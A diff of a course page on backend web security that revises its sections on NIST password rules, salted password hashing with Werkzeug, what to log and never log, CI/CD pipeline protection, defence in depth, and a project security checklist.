-**Anomaly Detection & Alerting:**
-- Define rules for suspicious patterns:
-  - > 100 login failures from same IP in 5 minutes → block IP, alert
-  - Requests from a new geographic region for a specific user → flag for review
-  - A spike in 500 errors → trigger PagerDuty alert
-- **SIEM (Security Information and Event Management):** Correlates logs from multiple sources to identify security incidents — e.g., a failed login followed by a successful login from a different country within 5 minutes.
-
-**Log Rotation:**
-- Logs on individual servers are rotated (compressed, archived, deleted) to prevent filling up the disk.
-- Linux tool: `logrotate` — rotates logs daily/weekly, keeps N copies, compresses old logs.
-- Rotated logs must be **shipped to the central aggregator before being deleted** from the local disk.
+Your app shouldn't connect as the database's admin user (`root`, `postgres`). Create a user that can only do what the app needs (usually read and write its own tables, but not drop them), and use a more powerful one only for migrations. If the app is compromised, the attacker gets only that limited access.
 
 ---
+
+## Passwords
+
+### What to require from users
+
+The US standards body NIST publishes password guidelines (SP 800-63B). They overturned several old habits:
+
+| Old habit | Current advice | Why |
+|---|---|---|
+| Force a change every 90 days | Only when there's a sign of compromise | People just change `Password1` to `Password2` |
+| Require an uppercase letter, number and symbol | Don't impose composition rules | Produces predictable patterns like `P@ssw0rd!` |
+| Short maximum length | Allow at least 64 characters, including spaces | Long passphrases are both strong and memorable |
+| Security questions | Don't use them | The answers are often public or guessable |
+
+Instead:
+
+- Require a **minimum length** (8 characters at the very least; the 2025 revision asks for 15 when the password is the only login factor).
+- **Reject known-breached passwords**, using a list such as Have I Been Pwned's.
+- **Rate-limit** login attempts.
+- **Offer two-factor authentication**, preferably an authenticator app or security key rather than SMS, which can be stolen by swapping the victim's SIM.
+
+### How to store them
+
+Never store the password itself, and never in a form you can decrypt. Store a **password hash**:
+
+- **Hash** it: a one-way function, so the database never contains the password.
+- **Salt** it: add a random value per user before hashing, so two users with the same password get different hashes, and precomputed tables of common passwords ("rainbow tables") are useless.
+- Use a **slow** algorithm: bcrypt, scrypt or Argon2. Plain SHA-256 and MD5 are designed to be fast, so a GPU can try billions of guesses per second against them.
+
+You don't have to build any of this yourself. Werkzeug, which comes with Flask, does all three:
 
 ## Worked example: hashing passwords with Werkzeug
-
-Flask already ships with Werkzeug, which can hash and check passwords safely. Never store the password itself.
 
 ``` { .python title="passwords.py" }
 from werkzeug.security import generate_password_hash, check_password_hash
@@ -588,7 +248,7 @@ print("right password? ", check_password_hash(h1, "hunter2"))
 print("wrong password? ", check_password_hash(h1, "Hunter2"))
 ```
 
-The last lines use Flask's **test client** to call the route without starting a server, so you can save the file and run `python passwords.py` to see the same output.
+Save it and run `python passwords.py`.
 
 **Output:**
 
@@ -605,20 +265,39 @@ wrong password?  False
     - `scrypt:32768:8:1` records the algorithm and cost, so `check_password_hash` knows how to verify it later.
     - You never "decrypt" a hash; you hash the login attempt and compare. Your hashes will differ from these because the salts are random.
 
-## Summary
+---
 
-!!! takeaways "Remember"
-    - Pin versions (`requirements.txt`) and audit them (`pip-audit`, Dependabot). Upgrade on purpose, not by accident.
-    - Log4Shell and the faker.js sabotage showed that one dependency can compromise everything that uses it.
-    - Secrets go in environment variables or a secrets manager, never in Git. Rotate any secret that leaks.
-    - Hash passwords with bcrypt or argon2 (salted and slow). Follow NIST: favour long passphrases and breach checks over forced complexity rules.
-    - Use parameterised queries or the ORM to prevent SQL injection, and give the app's database user only the permissions it needs.
+## Logging
 
-### Architectural takeaways
+Logs tell you what happened after something goes wrong, and can warn you while it is happening.
 
-### Defence in Depth — The Core Principle
+**Do log:** logins (successful and failed), password and permission changes, admin actions, access-denied errors, server errors, and for each request the time, endpoint, status code and duration.
 
-No single measure is sufficient. Layer multiple defences so that if one fails, others remain:
+**Never log:** passwords (even wrong ones), session cookies, JWTs, API keys, full card or ID numbers, or whole request bodies that may contain them. Anyone who can read the logs could reuse a logged token.
+
+Use log levels (`DEBUG`, `INFO`, `WARNING`, `ERROR`, `CRITICAL`) and keep production at `INFO` or above; debug logging everything costs storage and buries the useful lines.
+
+With more than one server, send all logs to one place (for example Grafana Loki or the ELK stack, covered in [Monitoring](../week11/08_monitoring_and_measuring.md)) and set alerts on patterns such as a burst of failed logins from one IP address.
+
+??? info "Deep dive: retention, rotation and security monitoring"
+    - **Retention:** audit and security logs often must be kept for one to seven years by law; debug logs for days or weeks.
+    - **Rotation:** on each server, `logrotate` compresses and deletes old log files so the disk doesn't fill up. Ship them to central storage first.
+    - **SIEM** (security information and event management) tools combine logs from many sources to spot attacks, such as a failed login followed by a successful one from another country five minutes later.
+    - **Sampling:** very busy services may log only a fraction of successful requests to save cost, but always log errors and security events.
+
+---
+
+## Deployment
+
+A CI/CD pipeline (such as GitHub Actions) that tests and deploys every change is good for security: every deploy is the same, it is recorded, and you can run `pip-audit`, secret scanning and tests on every commit and block the deploy if they fail.
+
+The pipeline itself holds your deployment keys, so protect it: store keys only as the platform's secrets, review third-party actions before using them, and never let untrusted input such as a pull request title end up in a shell command.
+
+---
+
+## Defence in depth
+
+No single measure is enough. Layer them, so that when one fails the next still holds:
 
 ```mermaid
 flowchart TD
@@ -633,26 +312,24 @@ flowchart TD
 
 *Defence in depth: an attacker must get past every layer, so one mistake is not fatal.*
 
-### Key Takeaways Table
+## Summary
 
-| Area | Key Practice |
-|---|---|
-| **Dependencies** | Pin versions; use lockfiles; run SCA (pip audit, Snyk); update with Dependabot |
-| **Supply Chain** | Minimize dependencies; pin exact versions; use private mirrors |
-| **Patching** | Patch OS, web server, runtime, and libraries promptly — automate where possible |
-| **Encryption in Transit** | TLS 1.2+ for all traffic; HSTS; mTLS for internal services |
-| **Network** | Expose minimum ports; DB never public; use VPCs and private subnets |
-| **DoS/DDoS** | CDN for edge mitigation; rate limiting; auto-scaling |
-| **CI/CD** | Automate deployments; security gates in pipeline; protect pipeline credentials |
-| **SSH** | Keys only; no root login; fail2ban; least privilege |
-| **Secrets** | Never in code or Git; use vaults/env vars; rotate and revoke immediately if leaked |
-| **Database** | Least privilege users; encrypted connections; connection pooling; no public access |
-| **Passwords** | Argon2id or bcrypt; salt built-in; check against breach databases; enforce MFA |
-| **Logging** | Centralize logs; never log secrets/passwords; set retention policies; alert on anomalies |
+!!! takeaways "Remember"
+    - Pin versions (`requirements.txt`) and audit them (`pip-audit`, Dependabot). Upgrade on purpose, not by accident.
+    - Log4Shell and the faker.js sabotage showed that one dependency can compromise everything that uses it.
+    - Secrets go in environment variables or a secrets manager, never in Git. Rotate any secret that leaks.
+    - Hash passwords with bcrypt or argon2 (salted and slow). Follow NIST: favour long passphrases and breach checks over forced complexity rules.
+    - Use parameterised queries or the ORM to prevent SQL injection, and give the app's database user only the permissions it needs.
 
----
+### Checklist for your project
 
-*← [Section 2: Frontend Security](./02_frontend_security.md)*
+- [ ] All queries go through the ORM or use parameters.
+- [ ] `requirements.txt` is pinned, and `pip-audit` reports nothing serious.
+- [ ] `SECRET_KEY` and every password come from the environment, and `.env` is in `.gitignore`.
+- [ ] Passwords are stored with `generate_password_hash`.
+- [ ] Login is rate-limited.
+- [ ] Logs contain no passwords or tokens.
+- [ ] The database is not reachable from the internet.
 
 ## Check yourself
 
